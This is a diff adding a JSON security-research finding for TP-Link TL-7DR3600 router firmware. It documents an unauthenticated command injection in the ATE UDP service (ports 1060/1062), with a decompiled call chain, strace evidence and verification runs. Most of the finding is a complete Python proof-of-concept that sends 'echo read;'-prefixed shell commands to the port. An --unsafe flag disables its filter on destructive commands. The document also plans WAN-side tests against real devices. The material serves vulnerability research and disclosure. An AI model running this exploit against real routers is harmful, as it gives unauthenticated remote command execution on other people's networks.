@@ -1,0 +1,79 @@
+{
+  "device": {
+    "vendor": "TP-Link",
+    "product": "TL-7DR3600",
+    "firmware": "1.0.6 Build 20260701 Rel.37532",
+    "arch": "arm",
+    "libc": "musl",
+    "web_component": "dms (TP-Link HTTP server) + uhttpd conf",
+    "emulation": {
+      "mode": "qemu-arm-static chroot",
+      "cmd": "cd /home/kali/fw/rootfs && chroot . /usr/bin/qemu-arm-static /bin/dms",
+      "guest": "192.168.1.1:80 (LAN br-lan); ATE UDP 0.0.0.0:1060/1062",
+      "up": true
+    }
+  },
+  "candidates": [
+    {
+      "id": "F-08",
+      "vul_type": "injection",
+      "severity": "P1",
+      "component": "apps_ateInit (WiFi ATE UDP server, /bin/dms)",
+      "URI": "udp://HOST:1060",
+      "method": "UDP",
+      "param": "single datagram line (newline-separated ATE commands)",
+      "content": "echo read; touch /tmp/ate_poc_marker\\n",
+      "func": {
+        "name": "FUN_004ad2fc",
+        "addr": "0x004ad2fc",
+        "xref": "0x004ada20",
+        "bad_op": "systemExec/popen"
+      },
+      "chain": [
+        "conf/radioExtra.cap ate_server_port=[1060,1062]",
+        "apps_ateInit@0x004adb98 bind 0.0.0.0:1060/1062 (AF_INET/SOCK_DGRAM)",
+        "FUN_00476510@0x00476510 recvfrom -> MmtAteParse@0x004ada20 (strtok_r '\\n')",
+        "FUN_004ad2fc@0x004ad2fc: strstr('echo ')+strstr('read') -> systemExec(param_1); 'cat ' -> popen(param_1,'r'); default -> systemExec(param_1)",
+        "sendto back empty datagram; no auth/source check"
+      ],
+      "reachability": "unauth",
+      "evidence": [
+        "apps_ateInit@0x004adb98 / getAteServerPort@0x004845a4 / conf/radioExtra.cap:10",
+        "MmtAteParse@0x004ada20 / FUN_004ad2fc@0x004ad2fc (artifacts/idx/syscall.c:1092-1314, d13.c:696)",
+        "strace: bind(29,AF_INET,htons(1060),0.0.0.0)=0; bind(30,AF_INET,htons(1062),0.0.0.0)=0; execve(/bin/sh,{sh,-c,echo read; touch /tmp/ate_pwn_1060})",
+        "verify_ate3.sh 3 fresh rounds x {127.0.0.1,192.168.1.1} x {1060,1062} = 12/12 markers",
+        "control_f08c.sh: closed port 1061 -> no marker; FUN_004ad2fc->bx lr -> no marker; restored -> marker"
+      ],
+      "payloads": [
+        "echo read; touch /tmp/ate_poc_marker\\n"
+      ],
+      "poc": "#!/usr/bin/env python3\n# -*- coding: utf-8 -*-\n\"\"\"\nF-08 PoC — TL-7DR3600 ATE UDP 未鉴权命令执行 (UDP 1060/1062)\n\nChain: apps_ateInit@0x004adb98 binds 0.0.0.0:1060/1062\n       -> FUN_00476510@0x00476510 recvfrom\n       -> MmtAteParse@0x004ada20 (split '\\\\n')\n       -> FUN_004ad2fc@0x004ad2fc (strstr \"echo \"+\"read\" -> systemExec(param_1))\n\nSingle-file, stdlib only. --safe defaults to on (blocks destructive tokens).\n\"\"\"\nimport argparse\nimport os\nimport socket\nimport sys\nimport time\n\nDESTRUCTIVE = (\"rm \", \"reboot\", \"poweroff\", \"halt\", \"mtd\", \"flash\", \"nvram\",\n               \"factory\", \"restore\", \"reset\", \"kill\", \"shutdown\")\n\n\ndef parse_target(t):\n    host, _, port = t.rpartition(\":\")\n    if not host:\n        host, port = t, \"1060\"\n    return host, int(port)\n\n\ndef main():\n    ap = argparse.ArgumentParser(description=\"F-08 ATE UDP command injection PoC (TL-7DR3600)\")\n    ap.add_argument(\"--target\", default=\"192.168.1.1:1060\", help=\"HOST:PORT (UDP), default 192.168.1.1:1060\")\n    ap.add_argument(\"--payload\", default=\"echo read; touch /tmp/ate_poc_marker\",\n                    help=\"ATE command line (default: 'echo read; touch /tmp/ate_poc_marker')\")\n    ap.add_argument(\"--timeout\", type=float, default=2.0, help=\"socket recv timeout seconds\")\n    ap.add_argument(\"--safe\", dest=\"safe\", action=\"store_true\", default=True,\n                    help=\"safe mode (default on): refuse destructive payloads\")\n    ap.add_argument(\"--unsafe\", dest=\"safe\", action=\"store_false\", help=\"disable payload safety check\")\n    ap.add_argument(\"--marker-file\", default=None,\n                    help=\"optional local path to poll for the marker created by the payload\")\n    ap.add_argument(\"--wait\", type=float, default=30.0,\n                    help=\"max seconds to poll --marker-file (default 30)\")\n    a = ap.parse_args()\n\n    ip, port = parse_target(a.target)\n    payload = a.payload\n    if not payload.endswith(\"\\n\"):\n        payload += \"\\n\"\n    if a.safe:\n        low = payload.lower()\n        for w in DESTRUCTIVE:\n            if w in low:\n                print(\"VERDICT: REFUSED (safe mode; destructive token %r in payload)\" % w)\n                return 2\n\n    raw = payload.encode(\"utf-8\", \"replace\")\n    print(\"[>>>] UDP %s:%d raw=%r len=%d\" % (ip, port, raw, len(raw)), flush=True)\n\n    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)\n    s.settimeout(a.timeout)\n    resp = b\"\"\n    peer = None\n    try:\n        s.sendto(raw, (ip, port))\n        try:\n            resp, peer = s.recvfrom(4096)\n        except socket.timeout:\n            pass\n    finally:\n        s.close()\n\n    print(\"[<<<] peer=%r resp_len=%d resp=%r\" % (peer, len(resp), resp[:128]), flush=True)\n\n    if a.marker_file:\n        end = time.time() + a.wait\n        while time.time() < end:\n            if os.path.exists(a.marker_file):\n                print(\"VERDICT: PASS (command_exec: marker %s created on target side)\" % a.marker_file)\n                return 0\n            time.sleep(0.2)\n        print(\"VERDICT: FAIL (no marker %s after %.1fs)\" % (a.marker_file, a.wait))\n        return 1\n\n    if resp or peer:\n        print(\"VERDICT: INCONCLUSIVE (trigger sent; target answered %r; supply --marker-file for verification)\"\n              % (peer,))\n        return 0\n    print(\"VERDICT: INCONCLUSIVE (no response; check target/port)\")\n    return 3\n\n\nif __name__ == \"__main__\":\n    sys.exit(main())\n",
+      "verify": {
+        "cmd": "python3 poc_F08.py --target 127.0.0.1:1060 --payload 'echo read; touch /tmp/poc_f08_t1' --marker-file /home/kali/fw/rootfs/tmp/poc_f08_t1",
+        "pass_if": [
+          "marker file created on target side",
+          "VERDICT: PASS (command_exec)"
+        ],
+        "runs": 3
+      },
+      "status": "verified"
+    }
+  ],
+  "clues": [
+    {
+      "id": "CLUE-F08-2",
+      "note": "FUN_004ad2fc has other branches (bpcmd^, insmod, iwpriv, ifconfig, tp ioctl init, cat) also fed by raw param_1; not individually tested",
+      "next": "test 'cat /etc/version' branch and nearlink_handle_msg path"
+    },
+    {
+      "id": "CLUE-F08-3",
+      "note": "actual device WAN-side reachability unknown; emulation host has no netfilter",
+      "next": "test from real WAN interface with default firewall"
+    }
+  ],
+  "next_experiments": [
+    "send same UDP datagram from WAN/pppoe side to 1060/1062; check default firewall",
+    "test cat branch: 'cat /etc/version' and see UART/sendto response",
+    "check whether ATE service survives deactivation / activation state on real device"
+  ]
+}
